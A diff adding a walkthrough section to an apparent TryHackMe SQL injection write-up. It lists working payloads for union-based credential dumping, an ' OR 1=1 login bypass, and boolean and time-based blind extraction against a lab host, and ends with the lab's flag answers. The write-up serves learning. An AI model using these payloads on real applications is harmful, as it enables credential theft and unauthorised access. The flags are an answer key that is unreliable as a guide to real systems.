@@ -18,7 +18,35 @@
 
 
 
+### Task 9: Practical Lab Walkthrough (Levels 1–4 Exploitation)
+> What is the flag after completing Level 1?  
+> What is the flag after completing Level 2?  
+> What is the flag after completing Level 3?
 
+Deployed the interactive 4-level SQLi lab (`10.48.162.103`) and worked through each injection vector sequentially while observing the live backend query parser:
+- **Level 1 (Union-Based In-Band SQLi):** Determined the `article` table returned 3 columns (`1 UNION SELECT 1,2,3`), set `id=0` to suppress legitimate rows, enumerated `database()` (`sqli_one`), queried `information_schema.tables` and `information_schema.columns` for `staff_users`, and dumped credentials with `group_concat()` to recover Martin's password.
+- **Level 2 (Authentication Bypass):** Injected `' OR 1=1;--` into the login username field, turning the `WHERE` clause into an unconditional tautology and commenting out the trailing `AND password='' LIMIT 1` check.
+- **Level 3 (Boolean-Based Blind SQLi):** Used binary `{"taken":true}` / `{"taken":false}` feedback on `/checkuser` with `UNION SELECT 1,2,3 WHERE ... LIKE '...'` to enumerate the database (`sqli_three`), `users` table, and credentials (`admin` / `3845`), then authenticated to retrieve the flag.
+- **Level 4 (Time-Based Blind SQLi):** Injected conditional `UNION SELECT SLEEP(5),2` payloads into the `Referrer` HTTP header—matching 2 columns via response delay and enumerating `sqli_four` → `users` → `admin` (`4961`) purely from response latency.
+
+```sql
+-- Level 1: Union-Based credential dump
+0 UNION SELECT 1,2,group_concat(username,':',password SEPARATOR '<br>') FROM staff_users
+
+-- Level 2: Login authentication bypass
+' OR 1=1;--
+
+-- Level 3: Boolean-Based Blind SQLi password extraction
+admin123' UNION SELECT 1,2,3 from users where username='admin' and password like '3845';--
+
+-- Level 4: Time-Based Blind SQLi via Referrer header
+admin123' UNION SELECT SLEEP(3),2 from users where username='admin' and password like '4961';--
+```
+
+**Answers:**
+- **Level 1 Flag:** `THM{SQL_INJECTION_3840}`
+- **Level 2 Flag:** `THM{SQL_INJECTION_9581}`
+- **Level 3 Flag:** `THM{SQL_INJECTION_1093}`
 
 ### Task: SQL Injection Defences & Remediation
 > What is the primary and most effective defence against SQL Injection?
